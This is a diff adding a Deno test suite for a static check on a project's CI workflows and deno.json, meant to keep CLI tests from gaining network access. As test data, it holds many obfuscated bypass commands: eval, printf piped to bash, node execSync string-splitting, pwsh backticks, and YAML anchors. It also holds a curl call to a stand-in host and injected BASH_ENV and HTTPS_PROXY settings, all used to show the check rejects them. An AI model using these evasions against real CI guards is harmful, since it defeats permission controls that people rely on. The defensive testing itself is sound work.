@@ -1,0 +1,490 @@
+// Runs the static check on the real packages/cli/deno.json and every workflow file, and shows it
+// fails on each shape the reviews found (U4.11a). See README.md, "Static workflow check".
+import { strict as assert } from "node:assert";
+import {
+  ALLOWED_RUNS,
+  ALLOWED_USES,
+  CLI_RUN,
+  checkSources,
+  denoCommands,
+  NAMESPACE_RUN,
+  NET_RUN,
+  netProblems,
+  testImportProblems,
+} from "./net-flags.ts";
+import { parseYamlSubset } from "./yaml-subset.ts";
+
+const read = (rel: string) => Deno.readTextFileSync(new URL(rel, import.meta.url));
+
+// Every .ts file under packages/cli, keyed by its path from there; and every directory path.
+function cliTree(dir = new URL("../../", import.meta.url), prefix = "", dirs: string[] = []) {
+  const files: Record<string, string> = {};
+  for (const e of Deno.readDirSync(dir)) {
+    const url = new URL(e.isDirectory ? `${e.name}/` : e.name, dir);
+    if (e.isDirectory) {
+      dirs.push(`${prefix}${e.name}`);
+      Object.assign(files, cliTree(url, `${prefix}${e.name}/`, dirs).files);
+    } else if (e.name.endsWith(".ts")) files[`${prefix}${e.name}`] = Deno.readTextFileSync(url);
+  }
+  return { files, dirs };
+}
+
+// Review r1 S3: a *.net.test.ts that imports another test file runs that file's tests with network.
+Deno.test("no file in packages/cli imports a test file", () => {
+  assert.deepEqual(testImportProblems(cliTree().files), []);
+});
+
+// Review r1 N1 / r3 N2: the net step's glob 'packages/cli/**/*.net.test.ts' would also match a
+// directory of plain tests named like a test file.
+Deno.test("no directory under packages/cli is named like a test file", () => {
+  assert.deepEqual(
+    cliTree().dirs.filter((d) => /\.test\.ts$/.test(d)),
+    [],
+  );
+});
+
+Deno.test("testImportProblems: flags each way a module can pull in a test file", () => {
+  assert.deepEqual(testImportProblems({ "a.net.test.ts": 'import { startRecorder } from "./recorder.ts";' }), []);
+  // Built from T so this file's own source holds no test-file import for the check above to find.
+  const T = ".test.ts";
+  const cases: [string, RegExp][] = [
+    [`import "./sync${T}";`, /a\.net\.test\.ts imports \.\/sync\.test\.ts/],
+    [`import { x } from '../sync${T}';`, /imports \.\.\/sync\.test\.ts/],
+    [`export * from "./b.net${T}";`, /imports \.\/b\.net\.test\.ts/],
+    [`await import("./sync${T}");`, /imports \.\/sync\.test\.ts/],
+    // Review r3 N1: a specifier built at run time, and require through node:module.
+    ['await import(["./sync", "test", "ts"].join("."));', /a\.net\.test\.ts: import\(\) of a specifier built at run time/],
+    ["const m = await import(name);", /import\(\) of a specifier built at run time/],
+    ['import { createRequire } from "node:module";', /createRequire can load any file/],
+  ];
+  // Review r4 N2: Deno also runs *_test.ts, test.ts and .test.{js,mjs,jsx,tsx,mts} files.
+  for (const name of ["helpers_test.ts", "test.ts", "x.test.mts", "x.test.js", "x_test.tsx"]) {
+    const spec = `./${name}`;
+    cases.push([`import "${spec}";`, new RegExp(`imports \\./${name.replaceAll(".", "\\.")}`)]);
+  }
+  for (const [src, expected] of cases) {
+    assert.match(testImportProblems({ "a.net.test.ts": src }).join("\n"), expected, src);
+  }
+  assert.deepEqual(testImportProblems({ "a.net.test.ts": 'import "./latest.ts"; import "./contest.ts";' }), []);
+  // A helper or CLI source is held to the same rule, so the import cannot go through it.
+  assert.match(testImportProblems({ "helper.ts": `import "./sync${T}";` }).join("\n"), /helper\.ts imports/);
+  assert.match(testImportProblems({ "src/x.ts": "await import(p);" }).join("\n"), /src\/x\.ts: import\(\)/);
+  // A plain test file runs in the no-network step, where a built import is harmless (net-denied.test.ts).
+  assert.deepEqual(testImportProblems({ "test/privacy/net-denied.test.ts": "await import(url);" }), []);
+  // Review r6 S1: CLI source never names the recorder's marker path (a forged marker; README.md "Limits").
+  const M = "__privacy_" + "recorder__";
+  assert.match(testImportProblems({ "src/x.ts": `Deno.statSync("/${M}/checked/1");` }).join("\n"), /src\/x\.ts: names the recorder marker path/);
+  assert.deepEqual(testImportProblems({ "test/privacy/recorder.ts": `const p = "/${M}/open";` }), []);
+});
+
+// Every file under .github/workflows and .github/actions except ci.yml, keyed by its path from the repo root.
+function otherWorkflows(): Record<string, string> {
+  const out: Record<string, string> = {};
+  const walk = (url: URL, rel: string) => {
+    let entries: Deno.DirEntry[];
+    try {
+      entries = [...Deno.readDirSync(url)];
+    } catch (e) {
+      if (e instanceof Deno.errors.NotFound) return;
+      throw e;
+    }
+    for (const e of entries) {
+      if (e.isDirectory) walk(new URL(`${e.name}/`, url), `${rel}${e.name}/`);
+      else if (/\.ya?ml$/.test(e.name) && `${rel}${e.name}` !== ".github/workflows/ci.yml") {
+        out[`${rel}${e.name}`] = Deno.readTextFileSync(new URL(e.name, url));
+      }
+    }
+  };
+  for (const d of ["workflows", "actions"]) walk(new URL(`../../../../.github/${d}/`, import.meta.url), `.github/${d}/`);
+  return out;
+}
+
+Deno.test("deno.json tasks and every workflow and action pass the check", () => {
+  const others = otherWorkflows();
+  assert.ok(Object.keys(others).length > 0, "no other workflow files found");
+  const problems = checkSources(read("../../deno.json"), read("../../../../.github/workflows/ci.yml"), others);
+  assert.deepEqual(problems, []);
+});
+
+// Each allowlisted command line still obeys the flag rules, so widening a flag in the allowlist
+// itself fails here. A deno command on packages/cli also needs --cached-only (test) or
+// --no-remote --no-npm (check), so the module loader cannot fetch (review r3 M1).
+Deno.test("every allowlisted run passes the deno flag rules", () => {
+  for (const run of ALLOWED_RUNS) {
+    for (const line of denoCommands(run)) assert.deepEqual(netProblems(line, line.includes("packages/cli")), [], line);
+  }
+  assert.ok(ALLOWED_RUNS.includes(CLI_RUN) && ALLOWED_RUNS.includes(NET_RUN) && ALLOWED_RUNS.includes(NAMESPACE_RUN));
+  assert.match(CLI_RUN, /deno test --config packages\/cli\/deno\.json --cached-only /);
+  assert.match(CLI_RUN, /deno check --config packages\/cli\/deno\.json --no-remote --no-npm /);
+  assert.match(NET_RUN, /deno test --config packages\/cli\/deno\.json --cached-only --allow-net=127\.0\.0\.1 /);
+});
+
+// Review r4 M1: the net step and the test:net task write Deno's permission audit log to the one file
+// the recorder reads, and may read only that file.
+Deno.test("the net step and the test:net task turn on the permission audit log", () => {
+  assert.match(NET_RUN, /out=\$\(DENO_AUDIT_PERMISSIONS=packages\/cli\/test\/privacy\/\.audit\.jsonl deno test /);
+  assert.match(NET_RUN, / --allow-read=packages\/cli\/test\/privacy\/\.audit\.jsonl /);
+  const tasks = (JSON.parse(read("../../deno.json")) as { tasks: Record<string, string> }).tasks;
+  assert.match(tasks["test:net"], /DENO_AUDIT_PERMISSIONS=test\/privacy\/\.audit\.jsonl deno test /);
+  assert.match(tasks["test:net"], / --allow-read=test\/privacy\/\.audit\.jsonl /);
+  // Review r5 M1: the log starts empty, and after the tests the whole log is scanned.
+  assert.match(NET_RUN, /^set -euo pipefail\nrm -f packages\/cli\/test\/privacy\/\.audit\.jsonl\n/);
+  assert.match(
+    NET_RUN,
+    /\nout=\$\(deno test --config packages\/cli\/deno\.json --cached-only --allow-read=packages\/cli\/test\/privacy\/\.audit\.jsonl packages\/cli\/test\/privacy\/audit-scan\.ts 2>&1\) \|\| status=\$\?\n/,
+  );
+  assert.ok(NET_RUN.indexOf("audit-scan.ts") > NET_RUN.indexOf("*.net.test.ts"), "the scan runs after the net tests");
+  assert.match(tasks["test:net"], /^rm -f test\/privacy\/\.audit\.jsonl && DENO_AUDIT_PERMISSIONS=/);
+  assert.match(tasks["test:net"], / && deno test --cached-only --allow-read=test\/privacy\/\.audit\.jsonl test\/privacy\/audit-scan\.ts$/);
+});
+
+Deno.test("netProblems allows the CLI test and check commands", () => {
+  for (const ok of [
+    "deno test --cached-only --config packages/cli/deno.json --allow-read --ignore=**/*.net.test.ts packages/cli/",
+    "out=$(deno test --cached-only --allow-net=127.0.0.1 'packages/cli/**/*.net.test.ts' 2>&1) || status=$?",
+    "deno check --no-remote --no-npm --config packages/cli/deno.json packages/cli/src/main.ts",
+  ]) {
+    assert.deepEqual(netProblems(ok, true), [], ok);
+  }
+});
+
+// The flag rules still apply to packages/cli/deno.json tasks and to each allowlisted run.
+Deno.test("netProblems: flags each way a deno command could get network", () => {
+  const cases: [string, RegExp][] = [
+    ["deno test --cached-only --allow-net packages/cli/", /--allow-net \(only/],
+    ["deno test --cached-only --allow-net=127.0.0.1,example.com x.net.test.ts", /only --allow-net=127.0.0.1 is allowed/],
+    ["deno test --cached-only --allow-net=127.0.0.1 packages/cli/", /only on `deno test` of \*\.net\.test\.ts/],
+    ["deno run --cached-only --allow-net=127.0.0.1 x.net.test.ts", /only `deno test` and `deno check`/],
+    ["deno test --cached-only -A packages/cli/", /grants every permission/],
+    ["deno test --cached-only --allow-all packages/cli/", /grants every permission/],
+    ["deno test --cached-only -RWN packages/cli/", /is --allow-net/],
+    ["deno test --cached-only --allow-import packages/cli/", /remote imports/],
+    ["deno test --cached-only -P packages/cli/", /permissions from the config file/],
+    ["deno test --cached-only --allow-run packages/cli/", /--allow-run is not an allowed flag/],
+    ["deno test --cached-only --allow-ffi packages/cli/", /--allow-ffi is not an allowed flag/],
+    ["deno test --cached-only $NET packages/cli/", /\$NET: a variable can hide a flag/],
+    ["deno test --cached-only --ignore=**/privacy/** packages/cli/", /--ignore=\*\*\/privacy\/\*\* is not an allowed flag/],
+    ["deno check packages/cli/src/main.ts && deno test --cached-only -A packages/cli/", /grants every permission/],
+    // Review r3 M1: without these the module loader can fetch npm:, jsr: and https specifiers.
+    ["deno test --allow-read packages/cli/", /needs --cached-only/],
+    ["deno check --no-npm packages/cli/src/main.ts", /needs --no-remote/],
+    ["deno check --no-remote packages/cli/src/main.ts", /needs --no-npm/],
+  ];
+  for (const [cmd, expected] of cases) {
+    const p = netProblems(cmd, true);
+    assert.ok(p.some((x) => expected.test(x)), `${cmd}: ${JSON.stringify(p)}`);
+  }
+});
+
+Deno.test("denoCommands joins continuations and skips comments", () => {
+  const text = "# deno test --allow-net\nrun: |\n  deno test \\\n    --allow-net packages/cli/\n";
+  assert.deepEqual(denoCommands(text), ["deno test --allow-net packages/cli/"]);
+});
+
+// ---- YAML subset ----
+
+Deno.test("parseYamlSubset: reads the shapes the workflows use", () => {
+  const doc = [
+    "on:",
+    "  push:",
+    "    branches: [main]",
+    '    paths: ["catalog/**"]',
+    "permissions: {}",
+    "jobs:",
+    "  t:",
+    "    runs-on: ubuntu-latest # a comment",
+    "    needs: [a, b]",
+    "    steps:",
+    "    - uses: x/y@1",
+    "      with:",
+    "        v: 'it''s'",
+    '        w: "1"',
+    "      # a comment line",
+    "    - run: |",
+    "        set -e",
+    "        # kept: inside the block",
+    "        if x; then",
+    "          y",
+    "        fi",
+    "",
+    "      name: two words (x)",
+  ].join("\n");
+  assert.deepEqual(JSON.parse(JSON.stringify(parseYamlSubset(doc))), {
+    on: { push: { branches: ["main"], paths: ["catalog/**"] } },
+    permissions: {},
+    jobs: {
+      t: {
+        "runs-on": "ubuntu-latest",
+        needs: ["a", "b"],
+        steps: [
+          { uses: "x/y@1", with: { v: "it's", w: "1" } },
+          { run: "set -e\n# kept: inside the block\nif x; then\n  y\nfi\n", name: "two words (x)" },
+        ],
+      },
+    },
+  });
+});
+
+// Review r3 M2: GitHub reads any YAML, so anything outside the subset is rejected, not skipped.
+Deno.test("parseYamlSubset: rejects every shape outside the subset", () => {
+  const cases: [string, string][] = [
+    ["flow mapping step", "steps:\n  - { run: 'deno test -A packages/cli/' }"],
+    ["flow mapping uses", "steps:\n  - {uses: actions/checkout@v4}"],
+    ["flow mapping value", "with: {a: b}"],
+    ["flow sequence of mappings", "steps: [{run: x}]"],
+    ["quoted key", 'steps:\n  - "run": deno test -A packages/cli/'],
+    ["single-quoted key", "'run': x"],
+    ["anchor", "x: &cmd deno test -A packages/cli/"],
+    ["alias", "run: *cmd"],
+    ["merge key", "job:\n  <<: *base"],
+    ["tag", "run: !!str deno test"],
+    ["folded scalar", "run: >\n  deno test\n  -A packages/cli/"],
+    ["indentation indicator", "run: |2\n    deno test"],
+    ["plain value on two lines", "run: deno test\n  -A packages/cli/"],
+    ["quoted value on two lines", 'run: "deno test\n  -A"'],
+    ["tab indentation", "a:\n\tb: c"],
+    ["complex key", "? run\n: x"],
+    ["nested sequence", "a:\n  - - x"],
+    ["duplicate key", "run: a\nrun: b"],
+    ["document marker", "a: b\n---\nc: d"],
+    ["plain value with ': '", "run: echo a: b"],
+    ["block scalar in a sequence", "a:\n  - |\n    x"],
+    // Review r4 S3: GitHub reads [key: value] as a flow mapping inside the list.
+    ["flow list item with ': '", "steps: [uses: ./.github/actions/run-cli]"],
+    ["flow list item ending in ':'", "a: [b:, c]"],
+    ["flow list item as an explicit key", "a: [? b]"],
+  ];
+  for (const [name, src] of cases) {
+    assert.throws(() => parseYamlSubset(src), /^Error: line \d+: /, name);
+  }
+});
+
+// ---- Workflow allowlist ----
+
+const CHECKOUT = Object.keys(ALLOWED_USES).find((u) => u.startsWith("actions/checkout@")) ?? "";
+const SETUP_DENO = Object.keys(ALLOWED_USES).find((u) => u.startsWith("denoland/setup-deno@")) ?? "";
+const pad = (s: string, n: number) =>
+  s
+    .split("\n")
+    .map((l) => (l ? " ".repeat(n) + l : l))
+    .join("\n");
+const runStep = (run: string, extra = "") => `      - ${extra ? `${extra}\n        ` : ""}run: |\n${pad(run, 10)}`;
+
+// A ci.yml with one deno job holding the three required steps, plus extra steps and job keys.
+function ciWith(extraSteps = "", opts: { runsOn?: string; defaults?: boolean; jobExtra?: string } = {}): string {
+  return [
+    "name: CI",
+    "on:",
+    "  pull_request:",
+    "jobs:",
+    "  deno:",
+    `    runs-on: ${opts.runsOn ?? "ubuntu-latest"}`,
+    ...(opts.defaults === false ? [] : ["    defaults:", "      run:", "        shell: bash"]),
+    ...(opts.jobExtra ? [opts.jobExtra] : []),
+    "    steps:",
+    `      - uses: ${CHECKOUT}`,
+    "        with:",
+    "          persist-credentials: false",
+    `      - uses: ${SETUP_DENO}`,
+    "        with:",
+    "          deno-version: 2.8.1",
+    runStep(CLI_RUN, 'name: CLI (Deno)\n        env:\n          NO_COLOR: "1"'),
+    runStep(NET_RUN),
+    runStep(NAMESPACE_RUN),
+    ...(extraSteps ? [extraSteps] : []),
+    "",
+  ].join("\n");
+}
+const goodJson = '{"tasks":{"test":"deno test --cached-only --allow-read ."}}';
+
+Deno.test("checkSources: the minimal allowlisted ci.yml passes", () => {
+  assert.deepEqual(checkSources(goodJson, ciWith()), []);
+});
+
+Deno.test("checkSources: deno.json tasks and permissions", () => {
+  assert.match(checkSources('{"tasks":{"test":"deno test --cached-only -A ."}}', ciWith()).join("\n"), /task test: -A grants/);
+  assert.match(checkSources('{"tasks":{"test":"deno test --allow-read ."}}', ciWith()).join("\n"), /task test: .*needs --cached-only/);
+  assert.match(checkSources('{"tasks":{"c":"deno check src/main.ts"}}', ciWith()).join("\n"), /task c: .*needs --no-remote/);
+  assert.match(checkSources('{"permissions":{"default":{"net":true}}}', ciWith()).join("\n"), /`permissions` key/);
+});
+
+Deno.test("checkSources: ci.yml must keep the two CLI test steps and the namespace run", () => {
+  for (const run of [CLI_RUN, NET_RUN, NAMESPACE_RUN]) {
+    const ci = ciWith().replace(pad(run, 10), pad("deno check supabase/functions/*/index.ts", 10));
+    assert.match(checkSources(goodJson, ci).join("\n"), /ci\.yml: no job runs the allowlisted step/, run.slice(0, 40));
+  }
+});
+
+// Every probe from reviews r1 to r3 is a run step in the deno job. None is on the allowlist, so each
+// fails by construction, whatever it hides.
+Deno.test("checkSources: every review probe fails as a run not on the allowlist", () => {
+  const probes = [
+    // r1
+    "deno test --allow-net packages/cli/",
+    "deno check packages/cli/src/main.ts && deno test --allow-net packages/cli/",
+    "~/.deno/bin/deno test --allow-net packages/cli/",
+    "bash -c 'deno test --allow-net packages/cli/'",
+    "deno test $NET packages/cli/",
+    "deno test --ignore=**/privacy/** packages/cli/",
+    // r2
+    "DENO_BIN=deno; $DENO_BIN test -A packages/cli/",
+    "$D test -A packages/cli/",
+    // biome-ignore lint/suspicious/noTemplateCurlyInString: shell text, not a template
+    '"${DENO_BIN:-deno}" test -A packages/cli/',
+    "d\\eno test -A packages/cli/",
+    "eval deno\\ test\\ -A\\ packages/cli/",
+    "echo -A | xargs deno test packages/cli/",
+    // biome-ignore lint/suspicious/noTemplateCurlyInString: shell text, not a template
+    't() { "$1" "$2" -A "${@:3}"; }\nt deno test packages/cli/',
+    // r3 M3
+    "printf 'de%sno test -%s packages/cli/' '' A | bash",
+    "bash <(printf 'de%sno test -%s packages/cli/' '' A)",
+    "node -e \"require('child_process').execSync('de'+'no test -'+'A pack'+'ages/cli/',{stdio:'inherit'})\"",
+    "bash scripts/run-cli-tests.sh",
+    "npm run cli-tests",
+    // r3 M4 (pwsh backticks)
+    "den`o test --al`low-net packages/cli/",
+    // Near misses: an allowlisted step with --cached-only dropped, or with a line added.
+    CLI_RUN.replace(" --cached-only", ""),
+    `${NET_RUN}\ncurl -s https://data.example/?x=1`,
+  ];
+  for (const probe of probes) {
+    const p = checkSources(goodJson, ciWith(runStep(probe))).join("\n");
+    assert.match(p, /ci\.yml: job deno, step 6: run is not on the allowlist/, probe);
+  }
+});
+
+Deno.test("checkSources: step and job keys, uses and with outside the allowlist fail", () => {
+  const cases: [string, RegExp][] = [
+    ["      - uses: actions/checkout@v4", /step 6: uses actions\/checkout@v4 is not on the allowlist/],
+    [`      - uses: ${SETUP_DENO}\n        with:\n          deno-version: canary`, /step 6: with for denoland\/setup-deno@\S+ is not the allowlisted one/],
+    [`      - uses: ${CHECKOUT}`, /step 6: with for actions\/checkout@\S+ is not the allowlisted one/],
+    ["      - uses: ./.github/actions/cli", /step 6: uses \.\/\.github\/actions\/cli is not on the allowlist/],
+    [runStep(NET_RUN, "continue-on-error: true"), /step 6: key continue-on-error is not allowed/],
+    [runStep(NET_RUN, "if: false"), /step 6: key if is not allowed/],
+    [runStep(NET_RUN, "working-directory: packages/cli"), /step 6: key working-directory is not allowed/],
+    [runStep(NET_RUN, "env:\n          DENO_DIR: /x"), /step 6: env DENO_DIR is not allowed/],
+    [runStep(NET_RUN, "shell: pwsh"), /step 6: shell pwsh \(only bash\)/],
+    ["      - name: nothing", /step 6: has neither run nor uses/],
+  ];
+  for (const [step, expected] of cases) {
+    assert.match(checkSources(goodJson, ciWith(step)).join("\n"), expected, step);
+  }
+  assert.match(checkSources(goodJson, ciWith("", { jobExtra: "    continue-on-error: true" })).join("\n"), /job deno: key continue-on-error is not allowed/);
+  assert.match(checkSources(goodJson, ciWith("", { jobExtra: "    if: false" })).join("\n"), /job deno: if "false" is not on the allowlist/);
+  assert.match(checkSources(goodJson, ciWith("", { jobExtra: "    container: denoland/deno" })).join("\n"), /job deno: key container is not allowed/);
+});
+
+// Review r3 M4: on a Windows runner the default shell is pwsh, where a backtick escapes a letter.
+Deno.test("checkSources: a deno job needs shell: bash on every run step", () => {
+  const p = checkSources(goodJson, ciWith("", { runsOn: "windows-latest", defaults: false })).join("\n");
+  assert.match(p, /job deno, step 3: run needs shell: bash/);
+  assert.match(checkSources(goodJson, ciWith("", { defaults: false })).join("\n"), /step 3: run needs shell: bash/);
+  const shellOnSteps = ciWith("", { defaults: false }).replaceAll("run: |", "shell: bash\n        run: |");
+  assert.deepEqual(checkSources(goodJson, shellOnSteps), []);
+  const pwshDefault = ciWith("").replace("        shell: bash", "        shell: pwsh");
+  assert.match(checkSources(goodJson, pwshDefault).join("\n"), /job deno: defaults must be exactly run\.shell: bash/);
+});
+
+// Review r3 M2 probes, each as a whole file: the check refuses the file rather than skipping the job.
+Deno.test("checkSources: review r3 YAML probes fail as files outside the YAML subset", () => {
+  const head = "jobs:\n  t:\n    runs-on: ubuntu-latest\n    steps:\n";
+  const probes = [
+    `${head}      - uses: actions/checkout@v4\n      - uses: denoland/setup-deno@v2\n      - { run: 'deno test -A packages/cli/' }\n`,
+    `${head}      - {uses: actions/checkout@v4}\n      - {uses: denoland/setup-deno@v2}\n      - run: deno test -A packages/cli/\n`,
+    `${head}      - uses: actions/checkout@v4\n      - "run": deno test -A packages/cli/\n`,
+    `x: &cmd deno test -A packages/cli/\n${head}      - uses: actions/checkout@v4\n      - run: *cmd\n`,
+  ];
+  for (const yml of probes) {
+    assert.match(checkSources(goodJson, ciWith(), { ".github/workflows/x.yml": yml }).join("\n"), /\.github\/workflows\/x\.yml: line \d+: /, yml);
+  }
+});
+
+Deno.test("checkSources: which jobs and files are held to the allowlist", () => {
+  // A job that names neither deno nor packages/cli is not checked.
+  const node = "jobs:\n  n:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v4\n      - run: npm test\n      - run: test -f deno.lock || true\n";
+  assert.deepEqual(checkSources(goodJson, ciWith(), { ".github/workflows/n.yml": node }), []);
+  // Any job that names deno is checked, in any file, and so is a composite action.
+  const other = "jobs:\n  o:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: actions/checkout@v4\n      - run: npx deno test -A packages/cli/\n";
+  assert.match(checkSources(goodJson, ciWith(), { ".github/workflows/o.yml": other }).join("\n"), /o\.yml: job o, step 1: uses actions\/checkout@v4 is not on the allowlist/);
+  const action = "runs:\n  using: composite\n  steps:\n    - run: deno test -A packages/cli/\n      shell: bash\n";
+  assert.match(
+    checkSources(goodJson, ciWith(), { ".github/actions/cli/action.yml": action }).join("\n"),
+    /action\.yml: runs, step 1: run is not on the allowlist/,
+  );
+  // A job that calls a reusable workflow, or uses a local action, is checked.
+  const reusable = "jobs:\n  r:\n    uses: ./.github/workflows/other.yml\n";
+  assert.match(checkSources(goodJson, ciWith(), { ".github/workflows/r.yml": reusable }).join("\n"), /job r: key uses is not allowed/);
+  const local = "jobs:\n  l:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: ./.github/actions/x\n      - run: npm test\n";
+  assert.match(checkSources(goodJson, ciWith(), { ".github/workflows/l.yml": local }).join("\n"), /job l, step 1: uses \.\/\.github\/actions\/x is not on the allowlist/);
+});
+
+// Review r4 S3: the flow form of a local-action step fails the file, as the block form fails the job.
+Deno.test("checkSources: a flow-list step with a local action fails the file", () => {
+  const wf = "name: x\non:\n  pull_request:\njobs:\n  l:\n    runs-on: ubuntu-latest\n    steps: [uses: ./.github/actions/run-cli]\n";
+  assert.match(checkSources(goodJson, ciWith(), { ".github/workflows/l.yml": wf }).join("\n"), /l\.yml: line 7: /);
+});
+
+// Review r4 S1: the three CLI runs count only in a job ci-ok needs, so a red step fails the gate.
+Deno.test("checkSources: the CLI runs must sit in a job ci-ok needs", () => {
+  const moved = ciWith().replace("  deno:\n", "  cli:\n");
+  assert.match(checkSources(goodJson, moved).join("\n"), /ci\.yml: no job runs the allowlisted step CLI net \(127\.0\.0\.1\) in a job ci-ok needs/);
+  // The real split from the review: the steps moved out of job deno into a new job cli.
+  const real = read("../../../../.github/workflows/ci.yml").replaceAll("\r\n", "\n");
+  const start = real.indexOf("      # U4.2: the CLI under Deno");
+  const end = real.indexOf("\n  db:\n");
+  assert.ok(start > 0 && end > start);
+  const header = [
+    "  cli:",
+    "    name: CLI privacy",
+    "    needs: changes",
+    "    if: needs.changes.outputs.code == 'true'",
+    "    runs-on: ubuntu-latest",
+    "    timeout-minutes: 10",
+    "    defaults:",
+    "      run:",
+    "        shell: bash",
+    "    steps:",
+    `      - uses: ${CHECKOUT}`,
+    "        with:",
+    "          persist-credentials: false",
+    `      - uses: ${SETUP_DENO}`,
+    "        with:",
+    "          deno-version: 2.8.1",
+  ].join("\n");
+  const split = `${real.slice(0, start)}\n${header}\n${real.slice(start, end)}\n${real.slice(end)}`;
+  assert.match(checkSources(goodJson, split).join("\n"), /no job runs the allowlisted step .* in a job ci-ok needs/);
+});
+
+// Review r4 S2: workflow-level env (BASH_ENV, DENO_DIR, HTTPS_PROXY) and defaults reach every step.
+Deno.test("checkSources: workflow-level env and defaults fail in a file with a checked job", () => {
+  for (const top of [
+    "env:\n  BASH_ENV: packages/cli/test/privacy/ci-env.sh\n",
+    "env:\n  DENO_DIR: .deno-cache\n  HTTPS_PROXY: http://proxy.example:3128\n",
+    "defaults:\n  run:\n    working-directory: packages/cli/test\n",
+  ]) {
+    const key = top.split(":")[0];
+    const ci = ciWith().replace("name: CI\n", `name: CI\n${top}`);
+    assert.match(checkSources(goodJson, ci).join("\n"), new RegExp(`ci\\.yml: workflow-level ${key} is not allowed`), top);
+    const other = `${top}jobs:\n  o:\n    runs-on: ubuntu-latest\n    steps:\n      - uses: ${CHECKOUT}\n        with:\n          persist-credentials: false\n      - run: deno check supabase/functions/*/index.ts\n        shell: bash\n`;
+    assert.match(checkSources(goodJson, ciWith(), { ".github/workflows/o.yml": other }).join("\n"), new RegExp(`o\\.yml: workflow-level ${key} is not allowed`), top);
+  }
+  // A workflow with no checked job may keep its own env.
+  const plain = "env:\n  FOO: bar\njobs:\n  n:\n    runs-on: ubuntu-latest\n    steps:\n      - run: npm test\n";
+  assert.deepEqual(checkSources(goodJson, ciWith(), { ".github/workflows/n.yml": plain }), []);
+});
+
+// ci.yml's ci-ok gate names deno but is pinned whole (CI_OK_JOB); any change to it is checked.
+Deno.test("checkSources: the ci-ok gate passes only as pinned", () => {
+  const real = read("../../../../.github/workflows/ci.yml");
+  const added = real.replace('          exit "$fail"', '          deno test -A packages/cli/\n          exit "$fail"');
+  assert.notEqual(added, real);
+  assert.match(checkSources(goodJson, added).join("\n"), /ci\.yml: job ci-ok, step 1: run is not on the allowlist/);
+  // biome-ignore lint/suspicious/noTemplateCurlyInString: workflow text, not a template
+  const envAdded = real.replace("          R_DENO: ${{ needs.deno.result }}", "          R_DENO: ${{ needs.deno.result }}\n          DENO_DIR: /x");
+  assert.notEqual(envAdded, real);
+  assert.match(checkSources(goodJson, envAdded).join("\n"), /ci\.yml: job ci-ok, step 1: env DENO_DIR is not allowed/);
+  // Only ci.yml's ci-ok is pinned: the same job in another file is held to the allowlist.
+  const ciOk = real.slice(real.indexOf("  ci-ok:"));
+  assert.match(checkSources(goodJson, ciWith(), { ".github/workflows/g.yml": `jobs:\n${ciOk}` }).join("\n"), /g\.yml: job ci-ok/);
+});
